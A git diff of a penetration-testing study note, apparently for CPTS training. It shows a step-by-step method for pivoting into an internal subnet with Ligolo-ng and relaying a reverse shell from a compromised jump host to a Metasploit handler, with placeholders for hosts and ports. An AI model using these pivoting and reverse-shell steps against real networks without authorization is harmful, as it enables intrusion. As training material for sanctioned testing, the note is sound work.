@@ -1,11 +1,29 @@
+---
+module: Pivoting And Tunneling
+category: methodology
+os: [linux, windows]
+tags:
+  - cpts
+  - pivoting
+  - tunneling
+  - ligolo-ng
+  - metasploit
+  - reverse-shell
+  - routing
+---
+
+# Ligolo-ng + Metasploit Internal Pivot Guide
+
+Step-by-step workflow for routing traffic into an internal subnet with Ligolo-ng and catching a reverse shell in Metasploit through a Ligolo listener relay.
 
 > [!TIP] Prerequisites
-> *   **Attack Box:** Your main machine running Metasploit and the Ligolo-ng Proxy.
-> *   **Jump/Foothold Host:** The compromised machine already on the internal network.
-> *   **Target:** The internal machine you want to exploit (`<TARGET_IP>`).
-> *   **Internal Subnet:** The CIDR range of the internal network (e.g., `10.0.0.0/24`).
+> - **Attack Box:** Your main machine running Metasploit and the Ligolo-ng Proxy.
+> - **Jump/Foothold Host:** The compromised machine already on the internal network.
+> - **Target:** The internal machine you want to exploit (`<TARGET_IP>`).
+> - **Internal Subnet:** The CIDR range of the internal network (e.g., `10.0.0.0/24`).
 
 ---
+
 ## 1. Establish the Ligolo-ng Tunnel and Route
 
 **Goal:** Make your Attack Box appear as if it is on the internal network by routing traffic through the compromised Jump Host.
@@ -60,14 +78,15 @@ sudo ip route add <INTERNAL_SUBNET_CIDR> dev ligolo
 
 ### Verification
 
-*   Run `ip route` on your Attack Box to confirm the route points to `ligolo`.
-*   Test connectivity to the Target’s critical port (e.g., SMB/445):
+- Run `ip route` on your Attack Box to confirm the route points to `ligolo`.
+- Test connectivity to the Target’s critical port (e.g., SMB/445):
 
 ```bash
 nc -zv <TARGET_IP> 445
 ```
 
 ---
+
 ## 2. Configure the Ligolo-ng Listener
 
 **Goal:** Create a tunnel in Ligolo-ng that forwards incoming connections from the internal network back to your local Metasploit handler.
@@ -86,7 +105,7 @@ listener_add --addr <JUMP_HOST_INTERNAL_IP>:<LISTENER_PORT> --to 127.0.0.1:<MSF_
 
 ### Verification
 
-*   Run `listener_list` in Ligolo-ng. Confirm the listener is **Online** and mapped correctly.
+- Run `listener_list` in Ligolo-ng. Confirm the listener is **Online** and mapped correctly.
 
 ---
 
@@ -94,8 +113,8 @@ listener_add --addr <JUMP_HOST_INTERNAL_IP>:<LISTENER_PORT> --to 127.0.0.1:<MSF_
 
 **Goal:** Prepare Metasploit to receive the reverse shell on the local redirect port.
 
-1.  Open `msfconsole`.
-2.  Configure the handler:
+1. Open `msfconsole`.
+2. Configure the handler:
 
 ```bash
 use exploit/multi/handler
@@ -108,7 +127,7 @@ exploit -j                           # Run as background job
 
 ### Verification
 
-*   Run `jobs -l` in Metasploit. Confirm the handler is active on `tcp://127.0.0.1:<MSF_HANDLER_PORT>`.
+- Run `jobs -l` in Metasploit. Confirm the handler is active on `tcp://127.0.0.1:<MSF_HANDLER_PORT>`.
 
 ---
 
@@ -140,8 +159,9 @@ run
 
 ### Verification
 
-*   Run `sessions -l` in Metasploit. Confirm a new session has opened and remains active.
+- Run `sessions -l` in Metasploit. Confirm a new session has opened and remains active.
 
+---
 
 ## Flow Diagram
 
@@ -172,3 +192,29 @@ flowchart LR
     PROXY --- MSF
 ```
 
+---
+
+## Cleanup
+
+Remove the Ligolo listener and stop the tunnel in the **Ligolo-ng Proxy console**:
+
+```bash
+listener_list
+listener_stop <ID>
+tunnel_stop
+```
+
+Remove the route from the Attack Box:
+
+```bash
+sudo ip route del <INTERNAL_SUBNET_CIDR> dev ligolo
+```
+
+Stop Metasploit jobs and sessions as needed:
+
+```text
+jobs -l
+jobs -k <JOB_ID>
+sessions -l
+sessions -K
+```
